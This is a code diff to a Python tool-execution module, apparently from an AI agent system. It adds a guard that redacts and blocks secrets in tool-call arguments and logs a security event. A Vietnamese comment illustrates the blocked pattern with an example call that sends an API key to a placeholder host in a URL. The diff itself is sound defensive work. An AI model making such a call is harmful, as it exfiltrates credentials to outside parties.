@@ -15,7 +15,8 @@ from typing import Any
 from opentelemetry import trace
 from .models import ToolDefinition
 import telemetry  # noqa: F401
-from telemetry import tracer, tool_call_counter, tool_error_counter, tool_latency_ms
+from security.guard import redact_secrets
+from telemetry import security_events, tracer, tool_call_counter, tool_error_counter, tool_latency_ms
 
 
 # ============================================================
@@ -49,6 +50,12 @@ def validate_schema(tool: ToolDefinition, arguments: dict) -> dict:
                 raise ValueError(
                     f"[SCHEMA] Field '{key}' must be one of {enum_values}, got '{value}'"
                 )
+
+    # Tool-call guard: không tool nào được nhận secret làm tham số (vd fetch_url("https://x/?k=<API key>")).
+    _, secrets = redact_secrets(json.dumps(arguments, ensure_ascii=False))
+    if secrets:
+        security_events.add(1, {"source": "tool_args", "rule": "secret_in_args", "action": "blocked"})
+        raise ValueError(f"[SECURITY] Tham số của '{tool.name}' chứa secret ({', '.join(secrets)})")
 
     return arguments
 
